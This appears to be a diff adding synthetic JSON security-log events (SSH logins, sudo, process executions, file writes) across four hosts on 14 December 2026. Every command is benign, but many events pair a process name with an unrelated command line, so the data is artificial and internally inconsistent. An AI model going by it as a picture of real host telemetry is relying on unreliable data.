+{"event": "file_write", "host": "db-01", "user": "sysadmin", "path": "/var/log/app.log", "process": {"name": "python3", "user": "sysadmin"}, "timestamp": "2026-12-14T04:22:09Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:22:15Z"}
+{"event": "process_exec", "host": "bastion", "user": "dev", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "dev"}, "timestamp": "2026-12-14T04:22:43Z"}
+{"event": "sudo", "host": "web-01", "user": "sysadmin", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:23:08Z"}
+{"event": "ssh_login", "host": "web-01", "user": "sysadmin", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:23:47Z"}
+{"event": "process_exec", "host": "db-01", "user": "backup", "process": {"name": "cat", "cmdline": "git pull", "user": "backup"}, "timestamp": "2026-12-14T04:24:11Z"}
+{"event": "sudo", "host": "db-01", "user": "deploy", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:24:24Z"}
+{"event": "process_exec", "host": "bastion", "user": "deploy", "process": {"name": "systemctl", "cmdline": "ls -la", "user": "deploy"}, "timestamp": "2026-12-14T04:24:59Z"}
+{"event": "ssh_login", "host": "web-01", "user": "dev", "src_ip": "192.0.2.31", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:25:23Z"}
+{"event": "process_exec", "host": "web-02", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:25:39Z"}
+{"event": "process_exec", "host": "web-01", "user": "dev", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "dev"}, "timestamp": "2026-12-14T04:26:13Z"}
+{"event": "ssh_login", "host": "web-02", "user": "backup", "src_ip": "192.0.2.10", "outcome": "failure", "method": "publickey", "timestamp": "2026-12-14T04:26:27Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:26:57Z"}
+{"event": "ssh_login", "host": "web-02", "user": "sysadmin", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:27:11Z"}
+{"event": "process_exec", "host": "web-01", "user": "dev", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "dev"}, "timestamp": "2026-12-14T04:27:19Z"}
+{"event": "process_exec", "host": "web-01", "user": "sysadmin", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "sysadmin"}, "timestamp": "2026-12-14T04:27:40Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "tail", "cmdline": "tail -f /var/log/nginx/access.log", "user": "backup"}, "timestamp": "2026-12-14T04:28:16Z"}
+{"event": "process_exec", "host": "bastion", "user": "sysadmin", "process": {"name": "tail", "cmdline": "python3 manage.py check", "user": "sysadmin"}, "timestamp": "2026-12-14T04:28:47Z"}
+{"event": "process_exec", "host": "web-01", "user": "dev", "process": {"name": "tail", "cmdline": "tail -f /var/log/nginx/access.log", "user": "dev"}, "timestamp": "2026-12-14T04:29:16Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "git", "cmdline": "cat /var/log/syslog", "user": "backup"}, "timestamp": "2026-12-14T04:29:27Z"}
+{"event": "ssh_login", "host": "bastion", "user": "deploy", "src_ip": "192.0.2.25", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:29:53Z"}
+{"event": "file_write", "host": "db-01", "user": "backup", "path": "/home/dev/notes.txt", "process": {"name": "python3", "user": "backup"}, "timestamp": "2026-12-14T04:30:07Z"}
+{"event": "file_write", "host": "web-01", "user": "backup", "path": "/home/dev/notes.txt", "process": {"name": "python3", "user": "backup"}, "timestamp": "2026-12-14T04:30:43Z"}
+{"event": "file_write", "host": "web-02", "user": "dev", "path": "/tmp/build.lock", "process": {"name": "python3", "user": "dev"}, "timestamp": "2026-12-14T04:31:04Z"}
+{"event": "sudo", "host": "bastion", "user": "dev", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:31:31Z"}
+{"event": "sudo", "host": "db-01", "user": "dev", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:31:56Z"}
+{"event": "process_exec", "host": "web-01", "user": "deploy", "process": {"name": "systemctl", "cmdline": "ls -la", "user": "deploy"}, "timestamp": "2026-12-14T04:32:01Z"}
+{"event": "file_write", "host": "bastion", "user": "backup", "path": "/var/log/app.log", "process": {"name": "python3", "user": "backup"}, "timestamp": "2026-12-14T04:32:31Z"}
+{"event": "process_exec", "host": "db-01", "user": "deploy", "process": {"name": "python3", "cmdline": "systemctl status nginx", "user": "deploy"}, "timestamp": "2026-12-14T04:32:42Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:33:16Z"}
+{"event": "ssh_login", "host": "db-01", "user": "sysadmin", "src_ip": "192.0.2.31", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:33:23Z"}
+{"event": "process_exec", "host": "web-01", "user": "deploy", "process": {"name": "cat", "cmdline": "ls -la", "user": "deploy"}, "timestamp": "2026-12-14T04:33:37Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:34:14Z"}
+{"event": "process_exec", "host": "bastion", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:34:54Z"}
+{"event": "process_exec", "host": "web-02", "user": "dev", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "dev"}, "timestamp": "2026-12-14T04:35:33Z"}
+{"event": "process_exec", "host": "bastion", "user": "dev", "process": {"name": "cat", "cmdline": "ls -la", "user": "dev"}, "timestamp": "2026-12-14T04:35:54Z"}
+{"event": "process_exec", "host": "web-02", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:36:16Z"}
+{"event": "ssh_login", "host": "bastion", "user": "backup", "src_ip": "192.0.2.10", "outcome": "failure", "method": "publickey", "timestamp": "2026-12-14T04:36:25Z"}
+{"event": "sudo", "host": "web-02", "user": "sysadmin", "outcome": "failure", "command": "/usr/bin/apt update", "timestamp": "2026-12-14T04:36:33Z"}
+{"event": "process_exec", "host": "bastion", "user": "deploy", "process": {"name": "docker", "cmdline": "cat /var/log/syslog", "user": "deploy"}, "timestamp": "2026-12-14T04:37:00Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "docker", "cmdline": "tail -f /var/log/nginx/access.log", "user": "backup"}, "timestamp": "2026-12-14T04:37:18Z"}
+{"event": "process_exec", "host": "web-01", "user": "sysadmin", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "sysadmin"}, "timestamp": "2026-12-14T04:37:40Z"}
+{"event": "process_exec", "host": "web-01", "user": "sysadmin", "process": {"name": "python3", "cmdline": "systemctl status nginx", "user": "sysadmin"}, "timestamp": "2026-12-14T04:37:56Z"}
+{"event": "process_exec", "host": "db-01", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:38:33Z"}
+{"event": "process_exec", "host": "web-02", "user": "deploy", "process": {"name": "git", "cmdline": "python3 manage.py check", "user": "deploy"}, "timestamp": "2026-12-14T04:39:12Z"}
+{"event": "sudo", "host": "web-02", "user": "deploy", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:39:30Z"}
+{"event": "ssh_login", "host": "db-01", "user": "deploy", "src_ip": "192.0.2.25", "outcome": "failure", "method": "publickey", "timestamp": "2026-12-14T04:39:42Z"}
+{"event": "process_exec", "host": "web-02", "user": "sysadmin", "process": {"name": "systemctl", "cmdline": "python3 manage.py check", "user": "sysadmin"}, "timestamp": "2026-12-14T04:39:54Z"}
+{"event": "process_exec", "host": "db-01", "user": "sysadmin", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "sysadmin"}, "timestamp": "2026-12-14T04:40:09Z"}
+{"event": "process_exec", "host": "db-01", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:40:15Z"}
+{"event": "process_exec", "host": "web-02", "user": "sysadmin", "process": {"name": "cat", "cmdline": "python3 manage.py check", "user": "sysadmin"}, "timestamp": "2026-12-14T04:40:49Z"}
+{"event": "process_exec", "host": "db-01", "user": "sysadmin", "process": {"name": "tail", "cmdline": "ls -la", "user": "sysadmin"}, "timestamp": "2026-12-14T04:41:06Z"}
+{"event": "process_exec", "host": "db-01", "user": "dev", "process": {"name": "git", "cmdline": "tail -f /var/log/nginx/access.log", "user": "dev"}, "timestamp": "2026-12-14T04:41:40Z"}
+{"event": "process_exec", "host": "bastion", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:41:54Z"}
+{"event": "file_write", "host": "web-01", "user": "dev", "path": "/var/log/app.log", "process": {"name": "python3", "user": "dev"}, "timestamp": "2026-12-14T04:42:23Z"}
+{"event": "process_exec", "host": "web-02", "user": "backup", "process": {"name": "python3", "cmdline": "git pull", "user": "backup"}, "timestamp": "2026-12-14T04:43:03Z"}
+{"event": "process_exec", "host": "web-01", "user": "sysadmin", "process": {"name": "python3", "cmdline": "git pull", "user": "sysadmin"}, "timestamp": "2026-12-14T04:43:38Z"}
+{"event": "process_exec", "host": "db-01", "user": "deploy", "process": {"name": "python3", "cmdline": "ls -la", "user": "deploy"}, "timestamp": "2026-12-14T04:44:17Z"}
+{"event": "ssh_login", "host": "db-01", "user": "deploy", "src_ip": "192.0.2.25", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:44:55Z"}
+{"event": "process_exec", "host": "bastion", "user": "sysadmin", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "sysadmin"}, "timestamp": "2026-12-14T04:45:14Z"}
+{"event": "ssh_login", "host": "bastion", "user": "dev", "src_ip": "192.0.2.25", "outcome": "failure", "method": "publickey", "timestamp": "2026-12-14T04:45:39Z"}
+{"event": "ssh_login", "host": "web-02", "user": "deploy", "src_ip": "192.0.2.31", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:46:04Z"}
+{"event": "process_exec", "host": "db-01", "user": "deploy", "process": {"name": "docker", "cmdline": "git pull", "user": "deploy"}, "timestamp": "2026-12-14T04:46:42Z"}
+{"event": "process_exec", "host": "web-02", "user": "dev", "process": {"name": "tail", "cmdline": "python3 manage.py check", "user": "dev"}, "timestamp": "2026-12-14T04:47:10Z"}
+{"event": "process_exec", "host": "web-02", "user": "backup", "process": {"name": "tail", "cmdline": "git pull", "user": "backup"}, "timestamp": "2026-12-14T04:47:39Z"}
+{"event": "process_exec", "host": "db-01", "user": "dev", "process": {"name": "tail", "cmdline": "systemctl status nginx", "user": "dev"}, "timestamp": "2026-12-14T04:48:06Z"}
+{"event": "process_exec", "host": "bastion", "user": "sysadmin", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "sysadmin"}, "timestamp": "2026-12-14T04:48:42Z"}
+{"event": "process_exec", "host": "bastion", "user": "sysadmin", "process": {"name": "tail", "cmdline": "python3 manage.py check", "user": "sysadmin"}, "timestamp": "2026-12-14T04:48:58Z"}
+{"event": "ssh_login", "host": "web-01", "user": "dev", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:49:05Z"}
+{"event": "sudo", "host": "web-02", "user": "backup", "outcome": "failure", "command": "/usr/bin/apt update", "timestamp": "2026-12-14T04:49:29Z"}
+{"event": "ssh_login", "host": "web-01", "user": "sysadmin", "src_ip": "192.0.2.25", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:49:35Z"}
+{"event": "file_write", "host": "web-01", "user": "dev", "path": "/home/dev/notes.txt", "process": {"name": "python3", "user": "dev"}, "timestamp": "2026-12-14T04:50:15Z"}
+{"event": "sudo", "host": "web-01", "user": "dev", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:50:46Z"}
+{"event": "process_exec", "host": "web-02", "user": "backup", "process": {"name": "python3", "cmdline": "docker ps", "user": "backup"}, "timestamp": "2026-12-14T04:51:10Z"}
+{"event": "ssh_login", "host": "db-01", "user": "backup", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:51:28Z"}
+{"event": "file_write", "host": "web-02", "user": "sysadmin", "path": "/var/log/app.log", "process": {"name": "python3", "user": "sysadmin"}, "timestamp": "2026-12-14T04:51:48Z"}
+{"event": "sudo", "host": "db-01", "user": "dev", "outcome": "success", "command": "/usr/bin/systemctl restart nginx", "timestamp": "2026-12-14T04:52:02Z"}
+{"event": "sudo", "host": "web-01", "user": "backup", "outcome": "failure", "command": "/usr/bin/apt update", "timestamp": "2026-12-14T04:52:13Z"}
+{"event": "ssh_login", "host": "web-01", "user": "sysadmin", "src_ip": "192.0.2.31", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:52:37Z"}
+{"event": "file_write", "host": "bastion", "user": "backup", "path": "/tmp/build.lock", "process": {"name": "python3", "user": "backup"}, "timestamp": "2026-12-14T04:52:54Z"}
+{"event": "process_exec", "host": "web-01", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:53:05Z"}
+{"event": "process_exec", "host": "web-01", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:53:30Z"}
+{"event": "process_exec", "host": "bastion", "user": "dev", "process": {"name": "tail", "cmdline": "tail -f /var/log/nginx/access.log", "user": "dev"}, "timestamp": "2026-12-14T04:53:44Z"}
+{"event": "process_exec", "host": "bastion", "user": "deploy", "process": {"name": "git", "cmdline": "docker ps", "user": "deploy"}, "timestamp": "2026-12-14T04:54:03Z"}
+{"event": "process_exec", "host": "web-02", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:54:39Z"}
+{"event": "ssh_login", "host": "db-01", "user": "backup", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:54:59Z"}
+{"event": "ssh_login", "host": "bastion", "user": "sysadmin", "src_ip": "192.0.2.10", "outcome": "success", "method": "publickey", "timestamp": "2026-12-14T04:55:30Z"}
+{"event": "process_exec", "host": "bastion", "user": "dev", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "dev"}, "timestamp": "2026-12-14T04:55:38Z"}
+{"event": "file_write", "host": "bastion", "user": "backup", "path": "/var/log/app.log", "process": {"name": "python3", "user": "backup"}, "timestamp": "2026-12-14T04:56:14Z"}
+{"event": "process_exec", "host": "web-02", "user": "backup", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "backup"}, "timestamp": "2026-12-14T04:56:22Z"}
+{"event": "process_exec", "host": "web-01", "user": "deploy", "process": {"name": "curl", "cmdline": "curl -s https://api.github.com/repos/example/app/releases", "user": "deploy"}, "timestamp": "2026-12-14T04:57:00Z"}
+{"event": "process_exec", "host": "web-01", "user": "backup", "process": {"name": "systemctl", "cmdline": "python3 manage.py check", "user": "backup"}, "timestamp": "2026-12-14T04:57:17Z"}
